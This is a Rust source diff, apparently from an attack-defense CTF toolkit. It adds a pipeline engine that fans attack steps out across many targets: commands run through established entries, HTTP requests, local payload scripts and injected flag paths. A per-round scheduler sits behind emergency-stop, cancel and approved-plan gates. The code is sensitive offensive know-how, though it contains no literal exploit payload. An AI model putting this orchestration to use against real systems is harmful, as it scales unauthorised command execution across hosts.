+    // 流水线攻击引擎（批次三 B——契约数据文件 + 扇出 + 运行实例控制）
+    // ------------------------------------------------------------------
+
+    /// 契约装载（`<config>/pipes/*.json`，文件名字典序）。坏文件进 errors
+    /// 诚实列（与动作面同规——编排面必须看得见坏数据）；目录缺席 = 零契约。
+    fn load_pipes(&self) -> Result<(Vec<PipeDef>, Vec<serde_json::Value>), String> {
+        let dir = self.require_config_dir()?.join("pipes");
+        let Ok(rd) = std::fs::read_dir(&dir) else {
+            return Ok((Vec::new(), Vec::new()));
+        };
+        let mut paths: Vec<std::path::PathBuf> = rd
+            .filter_map(|e| e.ok())
+            .map(|e| e.path())
+            .filter(|p| p.extension().is_some_and(|x| x == "json"))
+            .collect();
+        paths.sort(); // read_dir 序是平台细节——显式排序
+        let mut items = Vec::new();
+        let mut errors = Vec::new();
+        for f in paths {
+            let name = f
+                .file_name()
+                .map(|n| n.to_string_lossy().into_owned())
+                .unwrap_or_default();
+            let raw = match std::fs::read_to_string(&f) {
+                Ok(r) => r,
+                Err(e) => {
+                    errors.push(
+                        serde_json::json!({ "file": name, "error": format!("读取失败: {e}") }),
+                    );
+                    continue;
+                }
+            };
+            match serde_json::from_str::<PipeDef>(raw.trim_start_matches('\u{feff}'))
+                .map_err(|e| format!("JSON 解析失败: {e}"))
+                .and_then(|d| d.validate().map(|_| d))
+            {
+                Ok(d) => items.push(d),
+                Err(e) => errors.push(serde_json::json!({ "file": name, "error": e })),
+            }
+        }
+        Ok((items, errors))
+    }
+
+    /// 契约清单（pipe_list 臂）：全量投影 + 坏文件诚实列。
+    pub fn pipe_list(&self) -> Result<serde_json::Value, String> {
+        let (items, errors) = self.load_pipes()?;
+        let listed: Vec<serde_json::Value> = items.iter().map(|p| p.project()).collect();
+        Ok(serde_json::json!({
+            "count": listed.len(),
+            "items": listed,
+            "errors": errors,
+        }))
+    }
+
+    /// 契约详情（pipe_get 臂）：单契约全量（步骤 args 是未渲染模板）。
+    pub fn pipe_get(&self, pipe_id: &str) -> Result<serde_json::Value, String> {
+        crate::native_plugin::validate_bare_name(pipe_id)
+            .map_err(|e| format!("pipe_id 非法: {e}"))?;
+        let (items, _) = self.load_pipes()?;
+        let p = items.iter().find(|p| p.pipe_id == pipe_id).ok_or_else(|| {
+            format!(
+                "契约不存在: {pipe_id}（<config>/pipes/ 缺此文件——pipe_list 查看在场清单与坏文件）"
+            )
+        })?;
+        serde_json::to_value(p).map_err(|e| format!("契约投影失败: {e}"))
+    }
+
+    /// 契约保存（pipe_save 臂）：**保存即校验**——validate 全查（schema/
+    /// kind/降级语法/占位符拼写）非法拒存；合法写透 `<config>/pipes/
+    /// <pipe_id>.json`（手编面与工具面同目录同 schema——pipe_list 即见）。
+    pub fn pipe_save(&self, def: PipeDef) -> Result<serde_json::Value, String> {
+        def.validate()?;
+        let dir = self.require_config_dir()?.join("pipes");
+        std::fs::create_dir_all(&dir).map_err(|e| format!("契约目录创建失败: {e}"))?;
+        let path = dir.join(format!("{}.json", def.pipe_id));
+        let raw = serde_json::to_string_pretty(&def).map_err(|e| format!("契约序列化失败: {e}"))?;
+        std::fs::write(&path, raw).map_err(|e| format!("契约写入失败: {e}"))?;
+        Ok(serde_json::json!({
+            "saved": true,
+            "path": path.display().to_string(),
+            "pipe": def.project(),
+        }))
+    }
+
+    /// 流水线发起（pipe_run 臂）：**扇出 = 契约 × 目标清单**——每目标一个
+    /// 运行实例（独立线程步进 + 独立取消句柄），占位符按目标锚点注入目标
+    /// 上下文。前置臂 fail-loud 在任何线程发出前（不半执行）：script/harvest
+    /// 步诚实拒（批次 D/E 接线）/ exec 步入口对齐 / {cmd} 契约要命令 /
+    /// 目标清单非空且≤帽 / 目标与入口逐一实存。运行实例落档写透（每步一
+    /// 存——运行中可读进度）；estop/取消旗标步进间检查。
+    #[allow(clippy::too_many_arguments)]
+    pub fn pipe_run(
+        self: &Arc<Self>,
+        pipe_id: &str,
+        target_ids: &[String],
+        entry_ids: &[String],
+        entry_id: Option<&str>,
+        cmd: Option<&str>,
+        timeout_secs: Option<u64>,
+        vars: &BTreeMap<String, String>,
+    ) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        if self.estop.load(Ordering::SeqCst) {
+            return Err("急停冻结中——先释放急停再发起流水线".to_string());
+        }
+        self.ensure_match_live()?;
+        crate::native_plugin::validate_bare_name(pipe_id)
+            .map_err(|e| format!("pipe_id 非法: {e}"))?;
+        let (items, _) = self.load_pipes()?;
+        let def = items
+            .into_iter()
+            .find(|p| p.pipe_id == pipe_id)
+            .ok_or_else(|| {
+                format!("契约不存在: {pipe_id}（<config>/pipes/ 缺此文件——pipe_list 查看在场清单）")
+            })?;
+
+        // 前置臂：未接线步型诚实拒（契约可声明、执行臂批次 E 落地——script
+        // 已接线批次 D，本批只剩 harvest）。
+        let pending: Vec<&PipeStep> = def
+            .steps
+            .iter()
+            .filter(|s| s.kind == crate::model::pipe_step_kind::HARVEST)
+            .collect();
+        if !pending.is_empty() {
+            let names: Vec<String> = pending
+                .iter()
+                .map(|s| format!("{}（{}）", s.step_id, s.kind))
+                .collect();
+            return Err(format!(
+                "契约含未接线步型: {}——harvest 批次 E（缴获收割）落地；本批 exec/request/script 三型可执行",
+                names.join("、")
+            ));
+        }
+        // 载荷分发占位符前置闸：{payload_base}/{payload_token} 是活性事实
+        //（分发 URL），服务未启用 = 渲染出指向不存在的假 URL——前置诚实拒。
+        let uses_payload = def.steps.iter().any(|s| {
+            s.args
+                .values()
+                .any(|v| v.contains("{payload_base}") || v.contains("{payload_token}"))
+        });
+        if uses_payload {
+            let serving = self
+                .payload_state_cached()
+                .ok()
+                .flatten()
+                .is_some_and(|s| s.enabled);
+            if !serving {
+                return Err(
+                    "契约引用 {payload_base}/{payload_token} 但载荷分发服务未启用——先 payload_serve 再发起"
+                        .to_string(),
+                );
+            }
+        }
+
+        // 扇出清单：目标非空 + 帽。
+        if target_ids.is_empty() {
+            return Err("目标清单空——扇出至少一个目标（target_ids 或 target_id）".to_string());
+        }
+        if target_ids.len() > PIPE_FANOUT_CAP {
+            return Err(format!(
+                "扇出超帽（≤{PIPE_FANOUT_CAP} 目标，现 {}）——大批量拆批发",
+                target_ids.len()
+            ));
+        }
+        let has_exec = def
+            .steps
+            .iter()
+            .any(|s| s.kind == crate::model::pipe_step_kind::EXEC);
+        // exec 步入口对齐：entry_ids 平行表（长度 = 目标数）或单值 entry_id
+        // 二选一；都没有 = 诚实拒。
+        let per_entry: Vec<Option<String>> = if !has_exec {
+            target_ids.iter().map(|_| None).collect()
+        } else if !entry_ids.is_empty() {
+            if entry_ids.len() != target_ids.len() {
+                return Err(format!(
+                    "entry_ids 与 target_ids 必须一一对应（现 {} 对 {}）",
+                    entry_ids.len(),
+                    target_ids.len()
+                ));
+            }
+            entry_ids
+                .iter()
+                .map(|e| Some(e.trim().to_string()))
+                .collect()
+        } else if let Some(e) = entry_id.map(str::trim).filter(|e| !e.is_empty()) {
+            target_ids.iter().map(|_| Some(e.to_string())).collect()
+        } else {
+            return Err(
+                "契约含 exec 步——entry_ids（与目标一一对应）或 entry_id（全目标共用）必填"
+                    .to_string(),
+            );
+        };
+        let cmd_clean = cmd.map(str::trim).filter(|c| !c.is_empty());
+        let cmd_needed = def.steps.iter().any(|s| {
+            s.kind == crate::model::pipe_step_kind::EXEC
+                && s.args
+                    .get("cmd")
+                    .map(|t| t.contains("{cmd}"))
+                    .unwrap_or(true)
+        });
+        if cmd_needed && cmd_clean.is_none() {
+            return Err(
+                "契约的 exec 步命令模板含 {cmd} 占位符——cmd 参数必填（要执行什么命令）".to_string(),
+            );
+        }
+
+        // 目标与入口逐一实存（fail-loud 在任何线程发出前）。
+        for (i, tid) in target_ids.iter().enumerate() {
+            self.resolve_target_anchor(Some(tid))?;
+            if let Some(eid) = &per_entry[i] {
+                let e = crate::store::EntryStore::load(&p.entries_dir(), eid)?
+                    .ok_or_else(|| format!("入口不存在: {eid}（目标 {tid} 的对位入口）"))?;
+                if e.exec.is_none() {
+                    return Err(format!(
+                        "入口 {eid} 未声明执行通道（exec 段缺席）——先经 entry_update 配置"
+                    ));
+                }
+            }
+        }
+
+        // 每目标一个运行实例：落档 + 注册取消句柄 + 起线程。
+        let mut dispatched = Vec::new();
+        let mut spawn_failed = Vec::new();
+        for (i, tid) in target_ids.iter().enumerate() {
+            let run = PipeRun {
+                schema_version: crate::model::PIPE_RUN_SCHEMA_VERSION,
+                run_id: new_id("prun"),
+                pipe_id: def.pipe_id.clone(),
+                pipe_title: def.title.clone(),
+                risk: def.risk.clone(),
+                status: crate::model::pipe_run_status::RUNNING.to_string(),
+                entry_id: per_entry[i].clone(),
+                target_id: Some(tid.clone()),
+                steps_total: def.steps.len() as u32,
+                started_ms: now_ms(),
+                finished_ms: None,
+                ok: false,
+                steps: Vec::new(),
+                notes: Vec::new(),
+            };
+            PipeRunStore::save(&p.pipe_runs_dir(), &run)?;
+            let cancel = Arc::new(AtomicBool::new(false));
+            let run_id = run.run_id.clone();
+            self.pipe_active
+                .lock()
+                .insert(run_id.clone(), cancel.clone());
+            // 逐迭代克隆 owned 值进线程（move 闭包按值捕获——def/per_entry/
+            // vars 不能被首轮搬走；cmd 的 &str 借用不能跨 'static）。
+            let def_owned = def.clone();
+            let entry_owned = per_entry[i].clone();
+            let cmd_owned = cmd_clean.map(str::to_string);
+            let vars_owned = vars.clone();
+            let engine = Arc::clone(self);
+            let spawned = std::thread::Builder::new()
+                .name(format!("gouchen-pipe-{run_id}"))
+                .spawn(move || {
+                    engine.pipe_worker(
+                        run,
+                        def_owned,
+                        entry_owned,
+                        cmd_owned,
+                        timeout_secs,
+                        vars_owned,
+                        cancel,
+                    );
+                });
+            match spawned {
+                Ok(_) => dispatched.push(serde_json::json!({
+                    "run_id": run_id,
+                    "target_id": tid,
+                    "entry_id": per_entry[i],
+                })),
+                Err(e) => {
+                    // 线程起不来：摘句柄 + 实例落档终态（诚实报，不假成功）。
+                    self.pipe_active.lock().remove(&run_id);
+                    if let Ok(Some(mut r)) = PipeRunStore::load(&p.pipe_runs_dir(), &run_id) {
+                        r.status = crate::model::pipe_run_status::FAILED.to_string();
+                        r.finished_ms = Some(now_ms());
+                        r.notes.push(format!("线程启动失败: {e}"));
+                        let _ = PipeRunStore::save(&p.pipe_runs_dir(), &r);
+                    }
+                    spawn_failed.push(tid.clone());
+                }
+            }
+        }
+        if dispatched.is_empty() {
+            return Err(format!(
+                "全部扇出实例线程启动失败: {}",
+                spawn_failed.join("、")
+            ));
+        }
+        let mut out = serde_json::json!({
+            "dispatched": dispatched.len(),
+            "runs": dispatched,
+        });
+        if !spawn_failed.is_empty() {
+            out["spawn_failed"] = serde_json::json!(spawn_failed);
+            out["note"] = serde_json::json!("部分实例线程启动失败——诚实列出，其余目标照常步进");
+        }
+        Ok(out)
+    }
+
+    /// 流水线 worker（独立线程）：逐目标步进——estop/取消/赛后闸步进间
+    /// 检查；声明降级链 retry:N 步败重试；on_fail 语义；每步完成写透落档
+    /// （运行中可读进度）；终态收口摘取消句柄。
+    /// 参数面 = 实例+契约+入口/命令/超时+调用方变量+取消句柄，宽度是扇出
+    /// worker 的固有形态（线程闭包按值捕获），非可归并坏味道。
+    #[allow(clippy::too_many_arguments)]
+    fn pipe_worker(
+        self: &Arc<Self>,
+        mut run: PipeRun,
+        def: PipeDef,
+        entry_id: Option<String>,
+        cmd: Option<String>,
+        timeout_secs: Option<u64>,
+        caller_vars: BTreeMap<String, String>,
+        cancel: Arc<AtomicBool>,
+    ) {
+        let run_id = run.run_id.clone();
+        let dir = self
+            .data_dir
+            .as_ref()
+            .map(|d| StorePaths::new(d).pipe_runs_dir());
+        let save = |r: &PipeRun| {
+            if let Some(d) = &dir {
+                let _ = PipeRunStore::save(d, r);
+            }
+        };
+        // 目标锚点 + 占位符表（调用方 vars 先入，锚点解析值后盖——锚点是
+        // 权威真相源；与 action_run 同规）。
+        let mut notes: Vec<String> = Vec::new();
+        let anchor = run
+            .target_id
+            .as_deref()
+            .and_then(|tid| self.resolve_target_anchor(Some(tid)).ok());
+        let Some((_, target)) = anchor else {
+            run.status = crate::model::pipe_run_status::FAILED.to_string();
+            run.finished_ms = Some(now_ms());
+            run.notes.push("目标锚点解析失败——实例终止".to_string());
+            save(&run);
+            self.pipe_active.lock().remove(&run_id);
+            return;
+        };
+        let mut vars = caller_vars;
+        vars.insert("target".to_string(), target.target_id.clone());
+        vars.insert("target_host".to_string(), target.host.clone());
+        if let Some(eid) = &entry_id {
+            vars.insert("entry_id".to_string(), eid.clone());
+        }
+        if let Some(c) = cmd.as_deref().map(str::trim).filter(|c| !c.is_empty()) {
+            vars.insert("cmd".to_string(), c.to_string());
+        }
+        let cfg_dir = self.require_config_dir().ok();
+        let profile = cfg_dir
+            .map(ProfileRegistry::new)
+            .and_then(|r| r.resolve(None).ok());
+        match profile.as_ref().and_then(|pf| pf.flag_dir_hint.clone()) {
+            Some(fd) => {
+                vars.insert("flag_dir".to_string(), fd);
+            }
+            None => notes
+                .push("档案未声明 environment.得分物路径——{flag_dir} 占位符原样保留".to_string()),
+        }
+        if let Some(r) = profile
+            .as_ref()
+            .and_then(|pf| pf.round.as_ref())
+            .and_then(|r| r.current_round(now_ms()))
+        {
+            vars.insert("round".to_string(), r.to_string());
+        }
+        // 载荷分发面占位符（payload_base/payload_token——批次 D 注入）：
+        // pipe_run 前置闸已保服务在册，此处按现值注入（服务中途停服 =
+        // 后续步渲染含字面占位符 → 步骤诚实失败，不做静默空串）。
+        if def.steps.iter().any(|s| {
+            s.args
+                .values()
+                .any(|v| v.contains("{payload_base}") || v.contains("{payload_token}"))
+        }) && let Ok(Some(st)) = self.payload_state_cached()
+            && st.enabled
+        {
+            let base = format!("http://{}:{}", primary_local_ip(), st.port);
+            vars.insert("payload_base".to_string(), base);
+            vars.insert("payload_token".to_string(), st.token);
+        }
+
+        // 步进循环。
+        let mut ok = true;
+        for s in &def.steps {
+            // 步进间三检查：急停 / 操作员取消 / 赛后闸。
+            if self.estop.load(Ordering::SeqCst) {
+                notes.push("急停触发——本步未执行，后续步骤全部跳过".to_string());
+                run.status = crate::model::pipe_run_status::CANCELLED.to_string();
+                break;
+            }
+            if cancel.load(Ordering::SeqCst) {
+                notes.push("操作员取消——后续步骤全部跳过".to_string());
+                run.status = crate::model::pipe_run_status::CANCELLED.to_string();
+                break;
+            }
+            if let Err(e) = self.ensure_match_live() {
+                notes.push(format!("赛后闸: {e}——流水线暂停终止"));
+                run.status = crate::model::pipe_run_status::CANCELLED.to_string();
+                break;
+            }
+            // 声明降级链 retry:N：步败重试 N 次（attempts 含首发；重试间
+            // 复查取消/急停——停车即时生效）。
+            let retries: u32 = s
+                .degrade
+                .first()
+                .and_then(|d| d.strip_prefix("retry:"))
+                .and_then(|v| v.parse::<u32>().ok())
+                .unwrap_or(0);
+            let mut attempts: u32 = 0;
+            let mut step;
+            loop {
+                attempts += 1;
+                step = self.pipe_run_step(s, entry_id.as_deref(), timeout_secs, &vars);
+                if (step.ok && step.expect_ok) || attempts > retries {
+                    break;
+                }
+                if self.estop.load(Ordering::SeqCst) || cancel.load(Ordering::SeqCst) {
+                    break;
+                }
+            }
+            step.attempts = attempts;
+            if attempts > 1 {
+                notes.push(format!(
+                    "步骤 {} 重试 {} 次后{}",
+                    s.step_id,
+                    attempts - 1,
+                    if step.ok && step.expect_ok {
+                        "成功"
+                    } else {
+                        "仍失败"
+                    }
+                ));
+            }
+            let step_ok = step.ok && step.expect_ok;
+            if !step_ok {
+                ok = false;
+                if !step.expect_ok {
+                    notes.push(format!(
+                        "步骤 {} expect 未命中——按 on_fail={}",
+                        s.step_id, s.on_fail
+                    ));
+                }
+                if s.on_fail == crate::model::action_on_fail::ABORT {
+                    // 失败步本体先落档（它执行过），只裁后续。
+                    run.steps.push(step);
+                    notes.push(format!(
+                        "步骤 {} 失败——on_fail=abort，后续步骤跳过",
+                        s.step_id
+                    ));
+                    break;
+                }
+            }
+            run.steps.push(step);
+            save(&run); // 每步写透——运行中可读进度
+        }
+        if run.status == crate::model::pipe_run_status::RUNNING {
+            run.status = if ok {
+                crate::model::pipe_run_status::DONE.to_string()
+            } else {
+                crate::model::pipe_run_status::FAILED.to_string()
+            };
+        }
+        // 取消/急停中止不算成功（ok 只由全步通过推导）。
+        run.ok = ok && run.status != crate::model::pipe_run_status::CANCELLED;
+        run.finished_ms = Some(now_ms());
+        run.notes.extend(notes);
+        save(&run);
+        if let Some(d) = &dir {
+            self.prune_pipe_runs(d);
+        }
+        self.pipe_active.lock().remove(&run_id);
+    }
+
+    /// 流水线单步执行（exec 步复用 entry_exec 单发循环；request 步走
+    /// step_request_execute 共用真相源 + expects_code 检查）。expect 判定
+    /// 基于记录内输出（判定与落档同源，不吃两套口径）。
+    fn pipe_run_step(
+        &self,
+        s: &crate::model::PipeStep,
+        entry_id: Option<&str>,
+        timeout_secs: Option<u64>,
+        vars: &BTreeMap<String, String>,
+    ) -> PipeRunStep {
+        let mk = |ok: bool,
+                  expect_ok: bool,
+                  code: Option<u16>,
+                  latency_ms: Option<u64>,
+                  output: String,
+                  error: Option<String>| PipeRunStep {
+            step_id: s.step_id.clone(),
+            title: s.title.clone(),
+            kind: s.kind.clone(),
+            ok,
+            expect_ok,
+            attempts: 1,
+            code,
+            latency_ms,
+            output_truncated: output.chars().count() > ACTION_STEP_OUTPUT_CAP,
+            output: output.chars().take(ACTION_STEP_OUTPUT_CAP).collect(),
+            error,
+        };
+        let bad = |error: String| mk(false, true, None, None, String::new(), Some(error));
+        match s.kind.as_str() {
+            crate::model::pipe_step_kind::EXEC => {
+                let Some(eid) = entry_id else {
+                    return bad("exec 步缺 entry_id".to_string());
+                };
+                let tmpl = s.args.get("cmd").map(String::as_str).unwrap_or("{cmd}");
+                let rendered = crate::model::render_placeholders(tmpl, vars);
+                if rendered.contains("{cmd}") && !vars.contains_key("cmd") {
+                    return bad("exec 步命令模板含 {cmd} 占位符且调用未给 cmd".to_string());
+                }
+                match self.entry_exec(eid, &rendered, timeout_secs, None) {
+                    Ok(v) => {
+                        let output = v["output"].as_str().unwrap_or_default().to_string();
+                        let mut expect_ok = s
+                            .expect
+                            .output_contains
+                            .iter()
+                            .all(|needle| output.contains(needle.as_str()));
+                        if let Some(want) = s.expect.expects_code {
+                            expect_ok &= v["code"].as_u64() == Some(want as u64);
+                        }
+                        let ok = v["code"].as_u64().is_none_or(|c| (100..600).contains(&c));
+                        mk(
+                            ok,
+                            expect_ok,
+                            v["code"].as_u64().map(|c| c as u16),
+                            v["latency_ms"].as_u64(),
+                            output,
+                            v["note"].as_str().map(|n| n.to_string()),
+                        )
+                    }
+                    Err(e) => bad(e),
+                }
+            }
+            crate::model::pipe_step_kind::REQUEST => {
+                match Self::step_request_execute(&s.args, vars, timeout_secs) {
+                    Ok(r) => {
+                        let mut expect_ok = s
+                            .expect
+                            .output_contains
+                            .iter()
+                            .all(|needle| r.body.contains(needle.as_str()));
+                        if let Some(want) = s.expect.expects_code {
+                            expect_ok &= r.code == want;
+                        }
+                        mk(
+                            true,
+                            expect_ok,
+                            Some(r.code),
+                            Some(r.latency_ms),
+                            r.body,
+                            r.body_truncated.then(|| "响应体触读取帽截断".to_string()),
+                        )
+                    }
+                    Err(e) => bad(e),
+                }
+            }
+            crate::model::pipe_step_kind::SCRIPT => {
+                // 脚本步（批次 D 接线）：载荷成员在操作机本地执行——解释器 +
+                // 参数模板（{payload_path}/{target} 等占位符注入）；expect
+                // 口径 output_contains 命中输出 / expects_code 对 exit code
+                //（非 HTTP 码）；exit code 非零 = 步骤失败。
+                let Some(pid) = s.args.get("payload_id") else {
+                    return bad(
+                        "script 步缺 payload_id（载荷成员——先 payload_add 入库）".to_string()
+                    );
+                };
+                let Some(interp) = s.args.get("interp") else {
+                    return bad("script 步缺 interp（解释器——python/sh/cmd…）".to_string());
+                };
+                let step_timeout = s
+                    .args
+                    .get("timeout_secs")
+                    .and_then(|v| v.parse::<u64>().ok())
+                    .or(timeout_secs);
+                match self.script_execute(
+                    pid,
+                    interp,
+                    s.args.get("args").map(String::as_str),
+                    s.args.get("ext").map(String::as_str),
+                    step_timeout,
+                    vars,
+                ) {
+                    Ok(r) => {
+                        let output = r["output"].as_str().unwrap_or_default().to_string();
+                        let mut expect_ok = s
+                            .expect
+                            .output_contains
+                            .iter()
+                            .all(|needle| output.contains(needle.as_str()));
+                        if let Some(want) = s.expect.expects_code {
+                            expect_ok &= r["code"].as_i64() == Some(want as i64);
+                        }
+                        let code = r["code"].as_i64();
+                        mk(
+                            code == Some(0),
+                            expect_ok,
+                            code.and_then(|c| u16::try_from(c).ok()),
+                            r["latency_ms"].as_u64(),
+                            output,
+                            match code {
+                                Some(0) | None => None,
+                                Some(c) => Some(format!("脚本退出码 {c}")),
+                            },
+                        )
+                    }
+                    Err(e) => bad(e),
+                }
+            }
+            other => bad(format!("未知步骤 kind: {other}")),
+        }
+    }
+
+    /// 运行实例清单（pipe_runs 臂）：帽内记录新在前投影 + 破损文件注记 +
+    /// 在场活动实例（running 态标 active——取消句柄在册）。
+    pub fn pipe_runs(&self) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        self.prune_pipe_runs(&p.pipe_runs_dir()); // 帽裁（终态收口外的兜底触发点）
+        let (items, notes) = PipeRunStore::list(&p.pipe_runs_dir());
+        let active = self.pipe_active.lock();
+        let listed: Vec<serde_json::Value> = items
+            .iter()
+            .map(|r| {
+                let mut v = r.project();
+                if active.contains_key(&r.run_id) {
+                    v["active"] = serde_json::json!(true);
+                }
+                v
+            })
+            .collect();
+        Ok(serde_json::json!({
+            "count": listed.len(),
+            "items": listed,
+            "notes": notes,
+        }))
+    }
+
+    /// 单条运行实例详情（pipe_run_get 臂——进度/全步骤记录）。
+    pub fn pipe_run_get(&self, run_id: &str) -> Result<serde_json::Value, String> {
+        let p = self.require_data_dir()?;
+        let r = PipeRunStore::load(&p.pipe_runs_dir(), run_id)?
+            .ok_or_else(|| format!("运行实例不存在: {run_id}"))?;
+        let mut v = serde_json::to_value(&r).map_err(|e| format!("运行实例投影失败: {e}"))?;
+        if self.pipe_active.lock().contains_key(run_id) {
+            v["active"] = serde_json::json!(true);
+        }
+        Ok(v)
+    }
+
+    /// 取消运行实例（pipe_cancel 臂）：置取消旗标——worker 步进间检查
+    /// （当前步跑完当前尝试即停，后续步骤跳过、实例终态 cancelled）。非
+    /// running 实例（已完成/不存在）诚实报——不幂等假成功。
+    pub fn pipe_cancel(&self, run_id: &str) -> Result<serde_json::Value, String> {
+        let flag = self.pipe_active.lock().get(run_id).cloned();
+        match flag {
+            Some(f) => {
+                f.store(true, Ordering::SeqCst);
+                Ok(serde_json::json!({
+                    "run_id": run_id,
+                    "cancel_requested": true,
+                    "note": "取消旗标已置——worker 步进间生效（当前步跑完当前尝试即停）",
+                }))
+            }
+            None => Err(format!(
+                "运行实例不在执行中: {run_id}（已完成或不存在——pipe_run_get 查终态）"
+            )),
+        }
+    }
+
+    /// 运行实例帽裁（>帽删最旧——started_ms 升序尾段；与动作史同规）。
+    fn prune_pipe_runs(&self, dir: &std::path::Path) {
+        let (runs, _) = PipeRunStore::list(dir);
+        if runs.len() <= ACTION_RUNS_CAP {
+            return;
+        }
+        for r in runs.iter().skip(ACTION_RUNS_CAP) {
+            let _ = std::fs::remove_file(dir.join(format!("{}.json", r.run_id)));
+        }
+    }
+
+    // -----------------------------------------------------------------------
+    // 周期调度器 + 行动计划（批次 C）
+    // -----------------------------------------------------------------------
+    //
+    // **NTP 运维注记**：轮次锚定与固定间隔都依赖本机墙钟——开赛前对时
+    // （NTP），时钟漂移会造成发车错轮/间隔漂移；调度表运行态（last_fired_*）
+    // 以本机时钟落档，回溯审计先核时钟。
+    //
+    // 触发三型：轮次锚定（档案 RoundAnchor + 轮内偏移；发车点落维护窗口
+    // 推迟到窗口尾同轮补发）/ 固定间隔（装载即重臂，历史欠账不补）/ 事件
+    // 触发（probe 重置疑似入队，冷却窗口防风暴）。错过轮次 = tick 看到本
+    // 轮已过且未发只补当前轮，跨轮跳过 + key_event 不补发。赛后闸复用
+    // ensure_match_live（闸内暂停，复赛重启恢复）；estop 暂停全部、release
+    // 恢复。免审红线：启用/发车必须挂 approved 计划——无批拒臂。
+
+    /// 调度表装载（mtime 热重载统一：mtime 未变吃缓存；引擎回写后缓存
+    /// 自失效——数据文件生效语义：执行中用已加载版本、下一轮生效）。
+    fn load_schedules_cached(&self) -> Result<Vec<Schedule>, String> {
+        let cfg = self.require_config_dir()?;
+        let mtime = std::fs::metadata(ScheduleStore::path(cfg))
+            .and_then(|m| m.modified())
+            .ok();
+        {
+            let cache = self.sched_cache.lock();
+            if let (Some(mt), Some((cmt, list))) = (mtime, cache.as_ref())
+                && mt == *cmt
+            {
+                return Ok(list.clone());
+            }
+        }
+        let list = ScheduleStore::load(cfg)?;
+        // 条目域校验（手编热重载与工具面同校验——坏条目诚实拒，不做静默
+        // 降级；调度器在 tick 顶把这个 Err 转成挂起注记，操作员可见）。
+        for s in &list {
+            s.validate_fields()
+                .map_err(|e| format!("调度表条目非法: {e}（需人工修复）"))?;
+        }
+        *self.sched_cache.lock() = mtime.map(|mt| (mt, list.clone()));
+        Ok(list)
+    }
+
+    /// 计划表装载（mtime 热重载同上）。
+    fn load_plans_cached(&self) -> Result<Vec<Plan>, String> {
+        let cfg = self.require_config_dir()?;
+        let mtime = std::fs::metadata(PlanStore::path(cfg))
+            .and_then(|m| m.modified())
+            .ok();
+        {
+            let cache = self.plans_cache.lock();
+            if let (Some(mt), Some((cmt, list))) = (mtime, cache.as_ref())
+                && mt == *cmt
+            {
+                return Ok(list.clone());
+            }
+        }
+        let list = PlanStore::load(cfg)?;
+        // 条目校验（手编面与工具面同校验——计划是免审自动化凭证，坏条目
+        // 诚实拒不静默载入；空 plan_id / 坏 status 词等全部拦在装载口）。
+        for p in &list {
+            p.validate()
+                .map_err(|e| format!("计划表条目非法: {e}（需人工修复）"))?;
+        }
+        *self.plans_cache.lock() = mtime.map(|mt| (mt, list.clone()));
+        Ok(list)
+    }
+
+    /// 计划表回写 + 缓存失效（plan_* 臂共用——单一漏斗）。
+    fn save_plans(&self, plans: &[Plan]) -> Result<(), String> {
+        let cfg = self.require_config_dir()?;
+        PlanStore::save(cfg, plans)?;
+        *self.plans_cache.lock() = None;
+        Ok(())
+    }
+
+    /// 调度表回写 + 缓存失效（schedule_* 臂与发车回写共用）。
+    fn save_schedules(&self, schedules: &[Schedule]) -> Result<(), String> {
+        let cfg = self.require_config_dir()?;
+        ScheduleStore::save(cfg, schedules)?;
+        *self.sched_cache.lock() = None;
+        Ok(())
+    }
+
+    /// 计划批准闸（免审自动化唯一凭证）：plan_id 必须 approved 且 cover
+    /// 含本调度。返回计划（发车事件留痕带计划号）。
+    fn sched_plan_gate(&self, sched: &Schedule) -> Result<Plan, String> {
+        let plans = self.load_plans_cached()?;
+        let plan = plans
+            .iter()
+            .find(|p| p.plan_id == sched.plan_id)
+            .ok_or_else(|| {
+                format!(
+                    "挂靠计划不存在: {}（plans.json 缺此条——计划面重建后调度须重挂）",
+                    sched.plan_id
+                )
+            })?;
+        if plan.status != plan_status::APPROVED {
+            return Err(format!(
+                "挂靠计划未批准（status={}）——免审自动化必须持批准计划（plan_approve）",
+                plan.status
+            ));
+        }
+        if !plan.cover.iter().any(|c| c == &sched.sched_id) {
+            return Err(format!(
+                "不在计划 {} 覆盖面内（cover 不含本 sched_id）——修订出新计划并重新批准",
+                plan.plan_id
+            ));
+        }
+        Ok(plan.clone())
+    }
+
+    /// 单次发车（tick 与 schedule_run_now 共用执行臂；计划闸 + 调度闸链）。
+    /// `round` = round_anchored 发车所属轮次（回写 last_round_fired 用；
+    /// 手动 run_now 传 None——不消费轮次标记，防双发语义保留给自动发车）。
+    /// 手动路径 run_now 自带操作员授权，不走计划闸；tick 路径必过。
+    fn sched_fire(
+        self: &Arc<Self>,
+        sched: &Schedule,
+        round: Option<u64>,
+        plan: Option<Plan>,
+    ) -> serde_json::Value {
+        let now = now_ms();
+        let dispatched = self.pipe_run(
+            &sched.pipe_id,
+            &sched.target_ids,
+            &sched.entry_ids,
+            sched.entry_id.as_deref(),
+            sched.cmd.as_deref(),
+            sched.timeout_secs,
+            &sched.vars,
+        );
+        let result = match &dispatched {
+            Ok(v) => serde_json::json!({ "ok": true, "runs": v["runs"], "count": v["count"] }),
+            Err(e) => serde_json::json!({ "ok": false, "error": e }),
+        };
+        // 运行态回写（round 轮次标记只由自动发车消费——手动不占轮）。
+        if (round.is_some() || plan.is_some())
+            && let Ok(cfg) = self.require_config_dir()
+            && let Ok(mut list) = ScheduleStore::load(cfg)
+        {
+            if let Some(s) = list.iter_mut().find(|s| s.sched_id == sched.sched_id) {
+                s.last_fired_ms = Some(now);
+                if let Some(r) = round {
+                    s.last_round_fired = Some(r);
+                }
+                s.last_result = Some(result.clone());
+            }
+            if let Err(e) = ScheduleStore::save(cfg, &list) {
+                self.startup_notes
+                    .lock()
+                    .push(format!("调度运行态回写失败（{}）: {e}", sched.sched_id));
+            }
+            *self.sched_cache.lock() = None;
+        }
+        // 全程 key_event 留痕（计划号+契约+目标+结果摘要）。
+        self.key_event(
+            if result["ok"].as_bool().unwrap_or(false) {
+                event_type::SCHED_FIRED
+            } else {
+                event_type::SCHED_FIRE_FAILED
+            },
+            sched.target_ids.first().map(|s| s.as_str()),
+            serde_json::json!({
+                "sched_id": &sched.sched_id,
+                "kind": &sched.kind,
+                "plan_id": plan.as_ref().map(|p| p.plan_id.clone()),
+                "pipe_id": &sched.pipe_id,
+                "targets": &sched.target_ids,
+                "round": round,
+                "result": result,
+            }),
+        );
+        result
+    }
+
